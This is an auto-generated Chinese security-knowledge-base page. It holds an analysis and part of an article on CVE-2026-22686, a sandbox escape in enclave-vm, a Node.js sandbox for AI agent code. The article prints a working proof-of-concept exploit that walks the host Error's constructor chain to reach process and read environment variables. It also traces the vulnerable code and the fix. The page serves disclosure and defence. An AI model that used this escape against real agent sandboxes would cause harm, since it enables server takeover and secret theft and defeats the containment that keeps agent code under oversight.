@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-22686：AI代理沙箱的完美逃逸 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-22686：AI代理沙箱的完美逃逸</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-19
+ · 作者：fastcoll111 · <a href="https://xz.aliyun.com/news/91312" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+enclave-vm 是一个基于 Node.js 的 JavaScript 沙箱工具，专为运行 AI 代理（AI Agent）代码设计，其目标是隔离不可信的用户代码、在受限环境中执行 JavaScript、防止恶意代码访问文件系统、网络等敏感资源。CVE-2026-22686 是该工具中一个被评为满评分的严重沙箱逃逸漏洞，影响版本低于 2.7.0 的所有版本。成功利用该漏洞的攻击者可在运行 enclave-vm 的服务器上执行任意操作（读写文件系统、发起网络请求、执行系统命令），导致远程代码执行（RCE）和服务器完全失陷。
+
+【时间线】
+- 漏洞存在于 enclave-vm &lt; 2.7.0 版本；
+- 修复版本为 enclave-vm 2.7.0，通过切断原型链并限制敏感对象暴露的方式修复（对应 GitHub 补丁 commit ed8bc43 及安全公告 GHSA-7qm7-455j-5p63）；
+- 本文发布于 2026-01-19，属于漏洞披露后的技术深度分析。
+
+【攻击原理】
+漏洞根因在于 enclave-vm 将宿主环境（Host Environment）的原生 Error 对象直接暴露给沙箱上下文，且未进行安全封装或原型链剥离，违反了最小权限原则。由于该 Error 对象保留了完整的 JavaScript 原型链，攻击者可利用原型链向上遍历（hostError -&gt; Error.prototype -&gt; Error -&gt; Function），最终访问到宿主环境中的 Function 构造函数，进而在宿主上下文中动态编译并执行任意 JavaScript 代码，完全绕过沙箱隔离机制。
+
+【攻击详情（利用链）】
+1. 攻击者在沙箱内调用不存在的工具 callTool(&#39;NON_EXISTENT_TOOL&#39;, {})，触发宿主侧 toolHandler 抛出异常；
+2. 宿主侧 double-vm-wrapper.ts 中 createHostCallToolProxy 的 catch 块创建包装错误 wrappedError = new Error(...)，并通过 wrappedError.cause = err 保留对主机原生 Error 的直接引用；
+3. 由于 async 函数中 throw 会自动转换为 Promise.reject(wrappedError)，该被拒绝的 Promise 被抛回给沙箱侧 parent-vm-bootstrap.ts 中的 innerCallTool；
+4. 沙箱侧代码缺少 .catch() 处理且 .then 没有第二个参数，wrappedError 被原样传递到沙箱用户代码的 catch 块；
+5. 攻击者通过 error.cause 获取宿主原生 Error 对象；
+6. 通过 hostError.constructor.constructor 获取宿主 Function 构造函数；
+7. 通过 FunctionConstructor(&#39;return process&#39;)() 获取 process 对象实现任意代码执行，可读取服务器工作目录（process.cwd()）、环境变量（process.env）等敏感信息，并可进一步读写文件系统、发起网络请求、执行系统命令。
+
+【攻击特征】
+- 利用 JavaScript 原型链继承机制实现沙箱逃逸，属于语言层面设计缺陷而非传统内存破坏类漏洞；
+- 攻击入口为 AI Agent 的工具调用机制，沙箱内恶意代码可通过故意触发宿主侧错误来获取宿主对象引用，威胁模型明确（Sandbox code can intentionally trigger host-side failures）；
+- 利用门槛低、无需特殊权限，危害极大（RCE、服务器完全失陷）；
+- 修复方案 createSafeError 采用七层纵深防御：① Object.setPrototypeOf(error, null) 切断真实原型链；② 以 Object.create(null) 构造的冻结 SafeConstructor 阻断 err.constructor.constructor 逃逸链；③ __proto__ 属性置空防止引擎或 polyfill 依赖；④ stack 置为 undefined 防止泄露宿主内部路径、模块名、行号等敏感信息；⑤ Object.freeze 冻结 error 与 SafeConstructor 防止运行时篡改 constructor、__proto__ 等属性；⑥ 所有 Object.defineProperty 均设置 enumerable: false、configurable: false，防止 for...in/Object.keys() 枚举内部结构并禁止删除/重定义属性；⑦ 以 createSafeError/createSafeTypeError 统一替代直接 new Error 的跨边界错误传递。
+
+该文章核心议题是 AI Agent 代码执行沙箱的安全隔离机制被绕过，属于 AI Agent 执行环境基础设施安全范畴，与标签库中 &#39;AI Agent安全&#39; 高度匹配；文章未涉及信令/通信安全、主机威胁检测与 APT 攻击技术、后量子密码及提示词注入等其他标签主题。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:12:58</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞来源
+一个满评分漏洞
+漏洞描述
+enclave-vm
+是一个基于 Node.js 的 JavaScript 沙箱工具，专为运行 AI 代理代码设计，目标是：隔离不可信的用户代码，在受限环境中执行 JavaScript，防止恶意代码访问文件系统、网络等敏感资源。它使用了 Node.js 的 VM 模块 或类似的机制构建隔离环境，但依赖于 JavaScript 的原型链和对象继承机制。
+在
+enclave-vm
+版本低于 2.7.0 的 JavaScript 沙箱实现中，存在一个严重的沙箱逃逸漏洞（Sandbox Escape）。当用户提供的代码在执行过程中抛出异常时，
+enclave-vm
+会将宿主环境（Host Environment）中的原生
+Error
+对象直接暴露给沙箱上下文。由于该
+Error
+对象保留了完整的 JavaScript 原型链，攻击者可利用其原型链向上遍历，最终访问到宿主环境中的
+Function
+构造函数。
+通过
+Function
+构造函数，攻击者能够在宿主上下文中动态编译并执行任意 JavaScript 代码，从而完全绕过沙箱隔离机制。成功利用此漏洞的攻击者可在运行
+enclave-vm
+的服务器上执行任意操作，包括但不限于读取/写入文件系统、发起网络请求、执行系统命令等，导致远程代码执行（RCE）和服务器完全失陷。
+漏洞原理
+该漏洞的根本原因在于未对暴露给沙箱的错误对象进行安全封装或原型链剥离，违反了最小权限原则。建议所有受影响用户立即升级至
+enclave-vm
+2.7.0 或更高版本，该版本已通过切断原型链并限制敏感对象暴露的方式修复此问题。
+漏洞分析
+当用户提供恶意代码
+async function exploit() {
+  try {
+    // 1. 调用不存在工具，触发Promise.reject(wrappedError)
+    await callTool(&#39;NON_EXISTENT_TOOL&#39;, {});
+    
+  } catch (error) {
+    // 2. 这里捕获到wrappedError
+    
+    // 3. 通过cause访问主机Error
+    const hostError = error.cause;
+    
+    // 4. 通过原型链获得Function
+    const FunctionConstructor = hostError.constructor.constructor;
+    
+    // 5. 执行任意代码
+    const process = FunctionConstructor(&#39;return process&#39;)();
+    
+    return {
+      compromised: true,
+      serverInfo: {
+        cwd: process.cwd(),
+        env: Object.keys(process.env)
+      }
+    };
+  }
+}
+沙箱调用不存在的工具，callTool返回Promise，await等待其完成
+parent-vm-bootstrap.ts文件的innerCallTool被调用（沙箱内的callTool就是这个函数）
+由于
+var promise = hostCallTool(toolName, sanitizedArgs);
+调用了hostCallTool函数，hostCallTool函数是通过__host_callTool__全局变量得到的，而__host_callTool__全局变量在double-vm-wrapper.ts文件内被赋予hostCallTool，hostCallTool又指向createHostCallToolProxy函数，这说明hostCallTool是来自于double-vm-wrapper.ts文件的，那么在执行该函数时，我们跳到double-vm-wrapper.ts文件去
+且看createHostCallToolProxy函数
+该函数返回的是一个async函数
+调用用户提供的toolHandler也就是这一段
+await callTool(&#39;THIS_TOOL_DOES_NOT_EXIST_XYZ&#39;, {});
+try {
+      const result = await toolHandler(toolName, resolvedArgs);
+      return sanitized;
+      
+    } catch (error: unknown) {
+      const err = error as Error;
+
+      const wrappedError = new Error(`Tool call failed: ${toolName} - ${err.message}`);
+      wrappedError.cause = err; // 保留对主机Error的直接引用
+      
+      throw wrappedError; // ⬅ 在async函数中throw → Promise.reject(wrappedError)
+    }
+如果没有用户所需要的工具就会抛出错误走到catch (error)进行
+然后创建包装错误，且保留对主机Error的直接引用
+而在JavaScript中，async函数有一个重要特性：
+它总是返回一个Promise。当你在async函数中
+throw
+时，实际上返回的是一个被拒绝（rejected）的Promise，因此自动转换为：return Promise.reject(wrappedError)。
+由于我们是通过parent-vm-bootstrap.ts文件中的
+var promise = hostCallTool(toolName, sanitizedArgs);
+这段代码走到double-vm-wrapper.ts文件的，那么
+Promise.reject(wrappedError)就会被抛回给promise
+function innerCallTool(toolName, args) {
+  // 3. 调用主机函数，返回Promise
+  var promise = hostCallTool(toolName, sanitizedArgs);
+  
+  ......
+  
+  return createSecureProxy(promise.then(function(result) {
+    return createSecureProxy(result);
+  }));
+}
+而在上面这段代码中，缺少.catch()处理且.then没有第二个参数，因此Promise.reject(wrappedError)就被抛回给沙箱
+async function exploit() {
+  try {
+    // 1. 调用不存在工具，触发Promise.reject(wrappedError)
+    await callTool(
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
